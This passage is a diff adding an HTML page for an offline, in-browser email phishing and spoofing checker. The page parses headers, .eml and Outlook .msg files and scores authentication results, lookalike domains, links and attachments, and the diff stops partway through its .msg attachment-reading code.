@@ -1,0 +1,1000 @@
+<!DOCTYPE html>
+<html lang="en-AU">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:; connect-src 'none'; form-action 'none'; base-uri 'none'">
+<meta name="referrer" content="no-referrer">
+<title>Email check</title>
+<meta name="claude:search" content="An offline email authenticity checker. Paste the full source or headers of an email, or drop an Outlook .msg or .eml file, and the page checks SPF, DKIM and DMARC results, sender alignment, lookalike domains, links, attachments and the delivery route without sending anything anywhere. A phishing and spoofing analyser that runs entirely in the browser.">
+<style>
+:root{color-scheme:light dark;--bg:light-dark(#eef0f5,#070f26);--panel:light-dark(#fff,#0f1a3a);--ink:light-dark(#101728,#e8ecf6);--mute:light-dark(#5a6478,#9aa5c0);--line:light-dark(#dde1ea,#24315a);--band:#0b1f4b;--acc:#e0115f;--ok:light-dark(#0f7a47,#4ccf8e);--warn:light-dark(#a35400,#f0a54a);--bad:light-dark(#c8102e,#ff6b81);--okbg:light-dark(#e3f5ec,#0d2f22);--warnbg:light-dark(#fff1de,#3a2a10);--badbg:light-dark(#fde6ea,#3d1019)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;overflow-x:clip}
+h1,h2,h3{line-height:1.1;margin:0}
+code,pre,.mono{font-family:ui-monospace,"Cascadia Mono",Consolas,Menlo,monospace;font-size:13.5px}
+code{overflow-wrap:anywhere}pre,.scroll{overflow-x:auto}
+button{font:inherit;min-height:44px;padding:0 18px;border-radius:8px;border:1px solid var(--line);background:var(--panel);color:var(--ink);cursor:pointer}
+button:focus-visible,textarea:focus-visible,input:focus-visible,summary:focus-visible{outline:3px solid var(--acc);outline-offset:2px}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<style>
+.top{background:var(--band);color:#fff;padding:28px 16px 30px}
+.top .in,main{max-width:1240px;margin:0 auto}
+.top h1{font-size:clamp(32px,5vw,48px);font-weight:750;letter-spacing:-.01em}
+.top p{margin:10px 0 0;max-width:68ch;color:#c9d3ec}
+.lock{display:inline-flex;gap:8px;align-items:center;margin-top:16px;padding:6px 12px;border-radius:99px;background:#ffffff14;border:1px solid #ffffff33;font-size:14px}
+.lock i{width:10px;height:10px;border-radius:50%;background:#4ccf8e;display:inline-block}
+</style>
+<header class="top"><div class="in">
+<h1>Is this email real?</h1>
+<p>Paste an email's full source or headers, or drop an Outlook .msg or .eml file. Everything is analysed inside this browser tab. The page is locked by a content security policy so it cannot send the email, or anything else, to any server.</p>
+<span class="lock"><i></i>Offline by design: network requests blocked, nothing stored</span>
+</div></header>
+
+<style>
+main{padding:20px 16px 48px;display:grid;gap:20px;grid-template-columns:minmax(0,1fr)}
+@media(min-width:1000px){main{grid-template-columns:minmax(0,6fr) minmax(0,6fr);align-items:start}}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px}
+.inp h2,.res h2{font-size:20px;margin-bottom:10px}
+textarea{width:100%;min-height:max(420px,58vh);resize:vertical;border:1px solid var(--line);border-radius:8px;padding:12px;background:light-dark(#f8f9fc,#0a1330);color:var(--ink);font:13.5px/1.45 ui-monospace,Consolas,Menlo,monospace}
+textarea.drag{border-color:var(--acc);border-style:dashed}
+.row{display:flex;flex-wrap:wrap;gap:8px;margin-top:12px}
+.pri{background:var(--acc);border-color:var(--acc);color:#fff;font-weight:650}
+.hint{font-size:14px;color:var(--mute);margin:8px 0 0}
+details{margin-top:14px;border-top:1px solid var(--line);padding-top:10px}
+summary{cursor:pointer;font-weight:600;min-height:32px}
+details ul{padding-left:20px;margin:8px 0;font-size:15px}
+details li{margin:4px 0}
+#trusted{min-height:140px}
+ol.how{margin:0 0 12px;padding-left:20px;font-size:15px}ol.how li{margin:4px 0}
+label.file{display:inline-flex;align-items:center;min-height:44px;padding:0 18px;border-radius:8px;border:1px solid var(--line);cursor:pointer}
+label.file input{position:absolute;opacity:0;width:1px;height:1px}
+label.file:focus-within{outline:3px solid var(--acc);outline-offset:2px}
+</style>
+<main>
+<section class="card inp" aria-labelledby="h-in">
+<h2 id="h-in">Give it the email</h2>
+<ol class="how">
+<li><b>Best:</b> drag the email from Outlook onto your desktop, then drop that .msg file in the box below (or use Open .msg).</li>
+<li><b>Or:</b> copy the email's <i>internet headers</i> (Outlook: open the email, File, Properties) and paste them here.</li>
+<li><b>Not enough on its own:</b> copying the visible text of the email. That checks links and wording but cannot prove who sent it.</li>
+</ol>
+<textarea id="src" spellcheck="false" autocomplete="off" placeholder="Paste the full message source or internet headers here, or drop an Outlook .msg or .eml file onto this box. A single email address also works."></textarea>
+<div class="row">
+<button class="pri" id="go">Analyse</button>
+<label class="file">Open .msg or .eml<input type="file" id="file" accept=".msg,.eml,.txt,message/rfc822,application/vnd.ms-outlook,text/plain"></label>
+<button id="clr">Clear</button>
+</div>
+<div class="row">
+<button id="s1">Phishing sample</button>
+<button id="s2">Genuine sample</button>
+</div>
+<p class="hint">Samples are made up, using reserved test addresses.</p>
+
+<details open>
+<summary>How to copy the full headers</summary>
+<ul>
+<li><b>Outlook (classic desktop):</b> open the message, File, Properties, copy everything in "Internet headers".</li>
+<li><b>New Outlook or Outlook on the web:</b> open the message, the three dots menu, View, View message source. Copy all of it.</li>
+<li><b>Gmail:</b> three dots menu, Show original, Copy to clipboard.</li>
+<li><b>Apple Mail:</b> select the email, then View, Message, Raw Source (Option + Command + U). In that window press Command + A, then Command + C, and paste here. Or drag the email to your Desktop and open the .eml file here. Dragging straight from Mail into the browser does not work.</li>
+<li><b>Outlook .msg file:</b> drag the message from Outlook to your desktop (or File, Save As), then drop the .msg file here. Received external mail keeps its full internet headers inside the file.</li>
+<li><b>Any client:</b> save the message as an .eml file and open it here.</li>
+</ul>
+<p class="hint">Copying only the visible text of an email can check links and wording, but cannot confirm who sent it.</p>
+</details>
+
+<details>
+<summary>Trusted domains</summary>
+<p class="hint">One per line. Used to spot lookalikes and brand impersonation. Kept only in this browser.</p>
+<textarea id="trusted" spellcheck="false" aria-label="Trusted domains"></textarea>
+<div class="row"><button id="tsave">Save list</button><button id="treset">Reset to defaults</button></div>
+</details>
+</section>
+
+<style>
+.res{display:grid;gap:20px}
+.empty{color:var(--mute)}
+.verdict{border-radius:12px;padding:22px 20px;color:#fff;background:var(--band);display:grid;gap:6px}
+.verdict.ok{background:#0f7a47}.verdict.warn{background:#a35400}.verdict.bad{background:#b00d28}.verdict.unk{background:#3c4660}
+.verdict h2{font-size:clamp(26px,4vw,38px);margin:0}
+.verdict p{margin:0;max-width:70ch;color:#ffffffe0}
+.prob{display:flex;gap:14px;align-items:center;margin-top:6px}
+.prob strong{white-space:nowrap;font-size:clamp(40px,7vw,60px);line-height:1;font-weight:800;letter-spacing:-.02em}
+.prob span{font-size:15px;color:#ffffffe8}.prob small{color:#ffffffb8;font-size:13px}
+.meter{height:10px;border-radius:5px;background:#ffffff33;overflow:hidden;margin:4px 0 6px}.meter i{display:block;height:100%;background:#fff;border-radius:5px}
+.contrib{display:grid;gap:6px;margin-top:10px}
+.cb{display:grid;grid-template-columns:minmax(0,1fr) 30% 3.2em;gap:10px;align-items:center;font-size:14px}
+.ct{height:8px;background:var(--line);border-radius:4px;overflow:hidden}.ct i{display:block;height:100%}
+i.up{background:var(--bad)}i.dn{background:var(--ok)}b.up{color:var(--bad)}b.dn{color:var(--ok)}.cb b{text-align:right}
+.why ul{margin:6px 0 0;padding-left:22px;display:grid;gap:6px;font-size:16.5px}
+.why h3{font-size:15px;margin:14px 0 0;color:var(--mute)}.why ul.minor{font-size:15px;color:var(--mute)}
+.why.bad{border-left:6px solid var(--bad)}.why.warn{border-left:6px solid var(--warn)}.why.ok{border-left:6px solid var(--ok)}.why.unk{border-left:6px solid #5a6478}
+.counts{display:flex;flex-wrap:wrap;gap:8px;margin-top:6px}
+.counts span{background:#ffffff26;border-radius:99px;padding:3px 12px;font-size:14px}
+.auth{display:grid;grid-template-columns:repeat(auto-fit,minmax(130px,1fr));gap:10px}
+.tile{border-radius:10px;padding:12px;border:1px solid var(--line)}
+.tile b{display:block;font-size:13px;color:var(--mute);font-weight:600}
+.tile strong{font-size:22px;display:block;line-height:1.2}
+.tile small{color:var(--mute);font-size:13px;overflow-wrap:anywhere;display:block}
+.t-ok{background:var(--okbg)}.t-ok strong{color:var(--ok)}
+.t-warn{background:var(--warnbg)}.t-warn strong{color:var(--warn)}
+.t-bad{background:var(--badbg)}.t-bad strong{color:var(--bad)}
+.kv{display:grid;grid-template-columns:8.5em minmax(0,1fr);gap:6px 12px;margin:0}
+.kv dt{color:var(--mute);font-size:14px}.kv dd{margin:0;overflow-wrap:anywhere}
+.find{list-style:none;padding:0;margin:0;display:grid;gap:8px}
+.find li{display:grid;grid-template-columns:28px minmax(0,1fr);gap:10px;padding:10px 12px;border-radius:8px;border:1px solid var(--line)}
+.find li.bad{background:var(--badbg)}.find li.warn{background:var(--warnbg)}.find li.ok{background:var(--okbg)}
+.find .ic{width:24px;height:24px;border-radius:50%;display:grid;place-items:center;font-weight:800;font-size:14px;color:#fff}
+.bad .ic{background:var(--bad)}.warn .ic{background:var(--warn)}.ok .ic{background:var(--ok)}.info .ic{background:#5a6478}
+.find b{display:block}.find span{color:var(--mute);font-size:14.5px;overflow-wrap:anywhere}
+table{width:100%;border-collapse:collapse;font-size:14.5px}
+th,td{text-align:left;padding:8px 6px;border-bottom:1px solid var(--line);vertical-align:top;overflow-wrap:anywhere}
+th{font-size:13px;color:var(--mute);font-weight:600}
+.pill{display:inline-block;font-size:12.5px;padding:1px 8px;border-radius:99px;margin:2px 4px 2px 0}
+.p-bad{background:var(--badbg);color:var(--bad)}.p-warn{background:var(--warnbg);color:var(--warn)}.p-ok{background:var(--okbg);color:var(--ok)}
+.hops{display:grid;gap:6px}
+.hop{display:grid;grid-template-columns:2em minmax(0,1fr) 5.5em;gap:8px;align-items:center;font-size:14px}
+.hop .n{color:var(--mute)}
+.hop .bar{height:8px;border-radius:4px;background:var(--acc);margin-top:4px;min-width:2px}
+.hop .d{text-align:right;color:var(--mute)}
+.note{font-size:14px;color:var(--mute)}
+@media(max-width:600px){.kv{grid-template-columns:minmax(0,1fr)}.kv dt{margin-top:6px}table{font-size:13px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:6.5em}.stack td::before{content:attr(data-l);float:inline-start;width:6em;margin-inline-start:-6.5em;color:var(--mute)}}
+</style>
+<section class="res" id="out" aria-live="polite">
+<div class="card empty">
+<h2>Results appear here</h2>
+<p>You also get a percentage likelihood of phishing or spoofing. The check looks at SPF, DKIM and DMARC results stamped by your mail server, whether the visible sender lines up with the domain that actually sent it, display name tricks, Reply-To redirection, lookalike and punycode domains, links whose text hides a different destination, risky attachments, pressure language, Microsoft 365 spam verdicts and the delivery route.</p>
+<p class="note">Try the phishing sample to see a full report.</p>
+</div>
+</section>
+</main>
+
+<style>
+footer{border-top:1px solid var(--line);padding:24px 16px 40px}
+footer .in{max-width:1240px;margin:0 auto;display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));font-size:14.5px;color:var(--mute)}
+footer h3{font-size:15px;color:var(--ink);margin-bottom:4px}
+footer p{margin:0}
+</style>
+<footer><div class="in">
+<div><h3>What "genuine" means here</h3><p>A pass means the message really came from the domain in the From line. It does not mean the content is safe: a compromised real mailbox passes every check. Unexpected payment or bank detail changes still need a call to a known number.</p></div>
+<div><h3>Why no live lookups</h3><p>Re-verifying a DKIM signature or confirming a mailbox exists means contacting DNS or mail servers, which would send data off this page. Instead it trusts the results your own receiving server already stamped in the top Authentication-Results header.</p></div>
+<div><h3>Trust the right header</h3><p>Anyone can forge headers added before the message reached you. Only the topmost Authentication-Results, added by your own server (its name is shown in the report), should be relied on.</p></div>
+</div></footer>
+
+<script>
+{
+const $ = id => document.getElementById(id);
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+
+/* ---------- reference data ---------- */
+const DEFAULT_TRUSTED = ['sa.gov.au','gov.au','ato.gov.au','my.gov.au','servicesaustralia.gov.au','microsoft.com','microsoftonline.com','office.com','office365.com','sharepoint.com','apple.com','google.com','paypal.com','linkedin.com','docusign.net','adobe.com','auspost.com.au','commbank.com.au','anz.com','westpac.com.au','nab.com.au','telstra.com.au','optus.com.au','amazon.com','amazon.com.au','dropbox.com','xero.com'];
+const SUFFIX = new Set(['com.au','net.au','org.au','gov.au','edu.au','asn.au','id.au','sa.gov.au','nsw.gov.au','vic.gov.au','qld.gov.au','wa.gov.au','tas.gov.au','act.gov.au','nt.gov.au','co.uk','org.uk','gov.uk','ac.uk','co.nz','govt.nz','org.nz','co.jp','com.br','co.in','com.sg','com.cn','co.za']);
+const FREEMAIL = new Set(['gmail.com','googlemail.com','outlook.com','hotmail.com','live.com','msn.com','yahoo.com','yahoo.com.au','icloud.com','me.com','aol.com','proton.me','protonmail.com','gmx.com','mail.com','bigpond.com','bigpond.net.au','optusnet.com.au','zoho.com','yandex.com']);
+const DISPOSABLE = new Set(['mailinator.com','guerrillamail.com','10minutemail.com','yopmail.com','trashmail.com','sharklasers.com','temp-mail.org','tempmail.com','getnada.com','dispostable.com','maildrop.cc']);
+const SHORTENERS = new Set(['bit.ly','tinyurl.com','t.co','goo.gl','ow.ly','is.gd','buff.ly','rebrand.ly','cutt.ly','t.ly','shorturl.at','rb.gy','tiny.cc']);
+const RISKY_TLD = new Set(['zip','mov','top','xyz','click','country','gq','tk','ml','cf','ga','work','support','rest','cam','lol','quest','sbs','cfd','icu']);
+const BAD_EXT = /\.(html?|shtml|svg|js|jse|vbs|vbe|wsf|hta|exe|scr|com|bat|cmd|ps1|lnk|iso|img|vhdx?|one|msi|jar|url|xll|cpl)$/i;
+const WARN_EXT = /\.(zip|rar|7z|gz|tar|cab|docm|xlsm|pptm|dotm|xlam|rtf)$/i;
+const PRESSURE = ['urgent','immediately','action required','suspended','locked','verify your account','confirm your identity','unusual sign-in','password expires','password will expire','within 24 hours','final notice','overdue','invoice','payment','wire transfer','bank details','gift card','update your details','mailbox is full','quota','shared a document','voicemail','docusign','click here','reactivate','unauthori'];
+
+/* ---------- trusted list ---------- */
+const store = { get(k){ try { return localStorage.getItem(k); } catch { return null; } }, set(k,v){ try { localStorage.setItem(k,v); } catch {} } };
+let TRUSTED = [];
+function loadTrusted(){
+  const s = store.get('emailcheck.trusted');
+  TRUSTED = (s ? s.split('\n') : DEFAULT_TRUSTED).map(x => x.trim().toLowerCase()).filter(Boolean);
+  $('trusted').value = TRUSTED.join('\n');
+}
+
+/* ---------- helpers ---------- */
+function orgDomain(d){
+  d = (d||'').toLowerCase().replace(/\.$/,'');
+  const l = d.split('.');
+  if (l.length >= 3 && SUFFIX.has(l.slice(-3).join('.'))) return l.slice(-4).join('.');
+  if (l.length >= 2 && SUFFIX.has(l.slice(-2).join('.'))) return l.slice(-3).join('.');
+  return l.slice(-2).join('.');
+}
+const isTrusted = d => !!d && TRUSTED.some(t => d === t || d.endsWith('.' + t));
+function lev(a,b){
+  const m=a.length,n=b.length; if(Math.abs(m-n)>3) return 9;
+  let p=Array.from({length:n+1},(_,i)=>i);
+  for(let i=1;i<=m;i++){ const c=[i]; for(let j=1;j<=n;j++) c[j]=Math.min(p[j]+1,c[j-1]+1,p[j-1]+(a[i-1]===b[j-1]?0:1)); p=c; }
+  return p[n];
+}
+const HOMO = {'а':'a','е':'e','о':'o','р':'p','с':'c','х':'x','у':'y','і':'i','ӏ':'l','ј':'j','ԁ':'d','ɡ':'g','ո':'n','ս':'u'};
+function skeleton(s){
+  return s.toLowerCase().replace(/./gu, c => HOMO[c] || c).replace(/rn/g,'m').replace(/vv/g,'w').replace(/0/g,'o').replace(/[1i|]/g,'l').replace(/5/g,'s').replace(/3/g,'e').replace(/-/g,'');
+}
+function brandOf(t){ const o = orgDomain(t); const b = o.split('.')[0]; return b.length >= 5 ? b : null; }
+function lookalike(domain){
+  domain = (domain||'').toLowerCase();
+  if (!domain || isTrusted(domain)) return null;
+  const out = [];
+  if (/xn--/.test(domain)) out.push({sev:'warn', msg:'uses punycode (international characters that can imitate normal letters)'});
+  if (/[^\x00-\x7f]/.test(domain)) out.push({sev:'warn', msg:'contains non-ASCII characters'});
+  const o = orgDomain(domain);
+  for (const t of TRUSTED){
+    const to = orgDomain(t);
+    if (o === to) continue;
+    if (skeleton(o) === skeleton(to)) { out.push({sev:'bad', msg:`is visually near-identical to ${t}`}); break; }
+    const ob = o.split('.')[0], tb = to.split('.')[0];
+    if (tb.length >= 5 && lev(ob, tb) <= (tb.length > 8 ? 2 : 1)) { out.push({sev:'bad', msg:`is one or two characters away from ${t}`}); break; }
+    const b = brandOf(t);
+    if (b && skeleton(domain).includes(skeleton(b))) { out.push({sev: domain.includes(b) ? 'warn' : 'bad', msg: domain.includes(b) ? `uses the name "${b}" but is not a ${to} domain` : `imitates the name "${b}" with swapped characters`}); break; }
+  }
+  return out.length ? out : null;
+}
+function decodeWords(s){
+  if (!s || !s.includes('=?')) return s || '';
+  s = s.replace(/(\?=)\s+(=\?)/g,'$1$2');
+  return s.replace(/=\?([^?]+)\?([BbQq])\?([^?]*)\?=/g, (m, cs, enc, txt) => {
+    try {
+      let bytes;
+      if (enc.toUpperCase() === 'B') bytes = Uint8Array.from(atob(txt), c => c.charCodeAt(0));
+      else bytes = qpBytes(txt.replace(/_/g,' '));
+      return decodeBytes(bytes, cs);
+    } catch { return m; }
+  });
+}
+function decodeBytes(bytes, cs){
+  try { return new TextDecoder((cs||'utf-8').trim().toLowerCase()).decode(bytes); }
+  catch { return new TextDecoder('utf-8').decode(bytes); }
+}
+const enc8 = new TextEncoder();
+function qpBytes(s){
+  s = s.replace(/=\r?\n/g,'');
+  const out = [];
+  for (let i = 0; i < s.length; i++){
+    const c = s[i];
+    if (c === '=' && /^[0-9A-Fa-f]{2}$/.test(s.substr(i+1,2))) { out.push(parseInt(s.substr(i+1,2),16)); i += 2; }
+    else { const code = c.charCodeAt(0); if (code < 128) out.push(code); else out.push(...enc8.encode(c)); }
+  }
+  return new Uint8Array(out);
+}
+function parseAddr(v){
+  v = decodeWords(v||'').trim();
+  if (!v) return null;
+  const all = [...v.matchAll(/<\s*([^<>\s]+@[^<>\s]+)\s*>/g)];
+  let addr = all.length ? all[all.length-1][1] : '';
+  let name = '';
+  if (addr) name = v.slice(0, v.lastIndexOf('<')).trim().replace(/^"|"$/g,'').trim();
+  else addr = (v.match(/([^\s<>"',;:]+@[^\s<>"',;]+)/)||[])[1] || '';
+  addr = addr.replace(/[>.]+$/,'');
+  const domain = (addr.split('@')[1]||'').toLowerCase();
+  return {raw:v, name, addr, domain, org: domain ? orgDomain(domain) : ''};
+}
+function param(v, p){
+  const m = (v||'').match(new RegExp(p + '\\*?\\s*=\\s*(?:"([^"]*)"|([^;\\s]+))','i'));
+  if (!m) return '';
+  let r = m[1] ?? m[2] ?? '';
+  const star = (v.match(new RegExp(p + '\\*\\s*=\\s*([^;]+)','i'))||[])[1];
+  if (star) { const x = star.trim().replace(/^"|"$/g,'').replace(/^[\w-]*'[\w-]*'/,''); try { r = decodeURIComponent(x); } catch { r = x; } }
+  return decodeWords(r);
+}
+
+/* ---------- MIME ---------- */
+function splitHB(raw){
+  const i = raw.search(/\n[ \t]*\n/);
+  if (i < 0) return [raw, ''];
+  return [raw.slice(0,i), raw.slice(i).replace(/^\n[ \t]*\n/,'')];
+}
+function parseHeaders(text){
+  const out = [];
+  text.replace(/\n[ \t]+/g,' ').split('\n').forEach(line => {
+    const m = line.match(/^([!-9;-~]+):\s?(.*)$/);
+    if (m) out.push({name:m[1].toLowerCase(), value:m[2].trim()});
+  });
+  return out;
+}
+const hget = (h,n) => (h.find(x => x.name === n)||{}).value;
+const hall = (h,n) => h.filter(x => x.name === n).map(x => x.value);
+function looksLikeHeaders(raw){
+  const lines = raw.split('\n').slice(0,40).filter(l => l.trim());
+  const hits = lines.filter(l => /^[A-Za-z][A-Za-z0-9-]{1,60}:\s/.test(l)).length;
+  return hits >= 3;
+}
+function walk(raw, acc, depth){
+  if (depth > 12) return;
+  const [htext, body] = splitHB(raw);
+  const h = parseHeaders(htext);
+  const ct = hget(h,'content-type') || 'text/plain';
+  const type = ct.split(';')[0].trim().toLowerCase();
+  const cte = (hget(h,'content-transfer-encoding')||'').toLowerCase().trim();
+  const disp = hget(h,'content-disposition') || '';
+  const fname = param(disp,'filename') || param(ct,'name');
+  if (type.startsWith('multipart/')){
+    const b = param(ct,'boundary');
+    if (!b) return;
+    const parts = body.split(new RegExp('^--' + b.replace(/[.*+?^${}()|[\]\\]/g,'\\$&') + '(?:--)?[ \\t]*$','m'));
+    parts.slice(1, -1).forEach(p => walk(p.replace(/^\n/,''), acc, depth+1));
+    if (parts.length === 2) walk(parts[1].replace(/^\n/,''), acc, depth+1);
+    return;
+  }
+  if (type === 'message/rfc822' && !/attachment/i.test(disp)) { walk(body, acc, depth+1); return; }
+  let bytes = null, text = null;
+  try {
+    if (cte === 'base64') bytes = Uint8Array.from(atob(body.replace(/[^A-Za-z0-9+/=]/g,'')), c => c.charCodeAt(0));
+    else if (cte === 'quoted-printable') bytes = qpBytes(body);
+  } catch { bytes = null; }
+  if (fname || /attachment/i.test(disp) || !(type.startsWith('text/'))){
+    acc.att.push({name: fname || '(unnamed ' + type + ')', type, size: bytes ? bytes.length : body.length, bytes});
+    if (!(type.startsWith('text/'))) return;
+  }
+  text = bytes ? decodeBytes(bytes, param(ct,'charset')) : body;
+  if (type === 'text/html') acc.html.push(text); else if (type.startsWith('text/')) acc.text.push(text);
+}
+
+/* ---------- Outlook .msg (OLE compound file, read locally) ---------- */
+function cfbRead(buf){
+  const dv = new DataView(buf), u8 = new Uint8Array(buf);
+  const sig = [0xD0,0xCF,0x11,0xE0,0xA1,0xB1,0x1A,0xE1];
+  if (u8.length < 512 || !sig.every((b,i) => u8[i] === b)) throw new Error('This is not an Outlook .msg file.');
+  const ss = 1 << dv.getUint16(0x1E,true), mss = 1 << dv.getUint16(0x20,true);
+  const nFat = dv.getUint32(0x2C,true), dirStart = dv.getUint32(0x30,true), cutoff = dv.getUint32(0x38,true);
+  const mfStart = dv.getUint32(0x3C,true); let dif = dv.getUint32(0x44,true); const nDif = dv.getUint32(0x48,true);
+  const END = 0xFFFFFFFA, off = n => (n + 1) * ss;
+  const fatSecs = [];
+  for (let i = 0; i < 109; i++){ const n = dv.getUint32(0x4C + i*4, true); if (n < END) fatSecs.push(n); }
+  for (let k = 0; k < nDif && dif < END && off(dif) + ss <= u8.length; k++){
+    const o = off(dif);
+    for (let i = 0; i < ss/4 - 1; i++){ const n = dv.getUint32(o + i*4, true); if (n < END) fatSecs.push(n); }
+    dif = dv.getUint32(o + ss - 4, true);
+  }
+  const fat = [];
+  fatSecs.slice(0, nFat).forEach(n => { const o = off(n); for (let i = 0; i < ss/4 && o + i*4 + 4 <= u8.length; i++) fat.push(dv.getUint32(o + i*4, true)); });
+  const chain = (start, tbl) => { const out = []; let n = start; while (n < END && n < tbl.length && out.length < 2e6){ out.push(n); n = tbl[n]; } return out; };
+  const readBig = (start, size) => {
+    const c = chain(start, fat), out = new Uint8Array(c.length * ss);
+    c.forEach((n,i) => out.set(u8.subarray(off(n), off(n) + ss), i*ss));
+    return size == null ? out : out.subarray(0, size);
+  };
+  const dir = readBig(dirStart), ents = [];
+  for (let o = 0; o + 128 <= dir.length; o += 128){
+    const d = new DataView(dir.buffer, dir.byteOffset + o, 128), nl = d.getUint16(0x40,true);
+    ents.push({name: nl > 2 ? new TextDecoder('utf-16le').decode(dir.subarray(o, o + Math.min(nl,64) - 2)) : '', type: d.getUint8(0x42), left: d.getUint32(0x44,true), right: d.getUint32(0x48,true), child: d.getUint32(0x4C,true), start: d.getUint32(0x74,true), size: d.getUint32(0x78,true)});
+  }
+  const root = ents[0];
+  const mini = readBig(root.start, root.size);
+  const mfat = [];
+  if (mfStart < END){ const b = readBig(mfStart); const v = new DataView(b.buffer, b.byteOffset, b.length); for (let i = 0; i + 4 <= b.length; i += 4) mfat.push(v.getUint32(i,true)); }
+  const readStream = e => {
+    if (e.size < cutoff){
+      const c = chain(e.start, mfat), out = new Uint8Array(c.length * mss);
+      c.forEach((n,i) => out.set(mini.subarray(n*mss, n*mss + mss), i*mss));
+      return out.subarray(0, e.size);
+    }
+    return readBig(e.start, e.size);
+  };
+  const kids = e => {
+    const out = [], seenK = new Set();
+    const t = i => { if (i >= ents.length || seenK.has(i)) return; seenK.add(i); const c = ents[i]; t(c.left); out.push(c); t(c.right); };
+    t(e.child); return out;
+  };
+  return {root, kids, readStream};
+}
+function lzfu(c){
+  const dv = new DataView(c.buffer, c.byteOffset, c.byteLength);
+  const raw = dv.getUint32(4,true), magic = dv.getUint32(8,true);
+  if (magic === 0x414C454D) return new TextDecoder('windows-1252').decode(c.subarray(16, 16 + raw));
+  if (magic !== 0x75465A4C) throw new Error('Unknown RTF compression');
+  const pre = '{\\rtf1\\ansi\\mac\\deff0\\deftab720{\\fonttbl;}{\\f0\\fnil \\froman \\fswiss \\fmodern \\fscript \\fdecor MS Sans SerifSymbolArialTimes New RomanCourier{\\colortbl\\red0\\green0\\blue0\r\n\\par \\pard\\plain\\f0\\fs20\\b\\i\\u\\tab\\tx';
+  const dict = new Uint8Array(4096); for (let i = 0; i < pre.length; i++) dict[i] = pre.charCodeAt(i);
+  let wp = pre.length, ip = 16; const out = [];
+  outer: while (ip < c.length){
+    const flags = c[ip++];
+    for (let b = 0; b < 8 && ip < c.length; b++){
+      if (flags & (1 << b)){
+        if (ip + 1 >= c.length) break outer;
+        const w = (c[ip] << 8) | c[ip+1]; ip += 2;
+        const o = w >> 4, l = (w & 15) + 2;
+        if (o === wp) break outer;
+        for (let k = 0; k < l; k++){ const ch = dict[(o + k) & 4095]; out.push(ch); dict[wp] = ch; wp = (wp + 1) & 4095; }
+      } else { const ch = c[ip++]; out.push(ch); dict[wp] = ch; wp = (wp + 1) & 4095; }
+    }
+  }
+  return new TextDecoder('windows-1252').decode(new Uint8Array(out.slice(0, raw)));
+}
+function rtfToHtml(r){
+  let out = '', i = 0, g = {skip:false, tag:false, sup:false, star:false};
+  const st = [], emit = x => { if (!g.skip && (g.tag || !g.sup)) out += x; };
+  const SKIP = new Set(['fonttbl','colortbl','stylesheet','info','pict','listtable','listoverridetable','generator','themedata','mhtmltag']);
+  while (i < r.length){
+    const c = r[i];
+    if (c === '{'){ st.push(g); g = {...g, star:false}; i++; continue; }
+    if (c === '}'){ g = st.pop() || g; i++; continue; }
+    if (c === '\r' || c === '\n'){ i++; continue; }
+    if (c !== '\\'){ emit(c); i++; continue; }
+    const n = r[i+1] || '';
+    if (n === "'"){ emit(String.fromCharCode(parseInt(r.substr(i+2,2),16) || 32)); i += 4; continue; }
+    if (n === '*'){ g.star = true; i += 2; continue; }
+    if (!/[a-z]/i.test(n)){ emit(n === '~' ? '\u00a0' : n === '_' ? '-' : n); i += 2; continue; }
+    const m = r.slice(i, i + 40).match(/^\\([a-z]+)(-?\d+)? ?/i);
+    if (!m){ i++; continue; }
+    i += m[0].length;
+    const w = m[1], p = m[2];
+    if (w === 'htmltag'){ g.tag = true; g.star = false; continue; }
+    if (g.star || SKIP.has(w)){ g.skip = true; g.star = false; continue; }
+    if (w === 'htmlrtf'){ g.sup = p !== '0'; continue; }
+    if (w === 'par' || w === 'line'){ emit('\n'); continue; }
+    if (w === 'tab'){ emit('\t'); continue; }
+    if (w === 'u'){ emit(String.fromCharCode((+p + 65536) % 65536)); if (r[i] === '?') i++; continue; }
+  }
+  return out;
+}
+function msgToMime(buf){
+  const C = cfbRead(buf);
+  const props = store => { const m = {_st:[]}; C.kids(store).forEach(e => { const x = e.name.match(/^__substg1\.0_([0-9A-F]{4})([0-9A-F]{4})$/i); if (x && e.type === 2) m[(x[1] + x[2]).toUpperCase()] = e; else if (e.type === 1) m._st.push(e); }); return m; };
+  const str = (m, id) => { if (m[id+'001F']) return new TextDecoder('utf-16le').decode(C.readStream(m[id+'001F'])).replace(/\0+$/,''); if (m[id+'001E']) return decodeBytes(C.readStream(m[id+'001E']),'windows-1252').replace(/\0+$/,''); return ''; };
+  const bin = (m, id) => m[id+'0102'] ? C.readStream(m[id+'0102']) : null;
+  const P = props(C.root);
+  const transport = str(P,'007D');
+  const subject = str(P,'0037'), fromName = str(P,'0042') || str(P,'0C1A');
+  const fromAddr = [str(P,'5D02'), str(P,'5D01'), str(P,'0065'), str(P,'0C1F')].find(x => /@/.test(x)) || '';
+  const body = str(P,'1000');
+  let html = '';
+  const hb = bin(P,'1013');
+  if (hb){ html = new TextDecoder('utf-8').decode(hb); if ((html.match(/\uFFFD/g)||[]).length > 3) html = decodeBytes(hb,'windows-1252'); }
+  else html = str(P,'1013');
+  let fromRtf = false;
+  if (!html){ const rb = bin(P,'1009'); if (rb){ try { const rtf = lzfu(rb); if (/\\fromhtml/.test(rtf)){ html = rtfToHtml(rtf); fromRtf = true; } } catch {} } }
+  const atts = P._st.filter(x => /^__attach_version1\.0_/i.test(x.name)).map(x => {
+    const A = props(x);
+    const embedded = A._st.some(y => /^__substg1\.0_3701000D$/i.test(y.name));
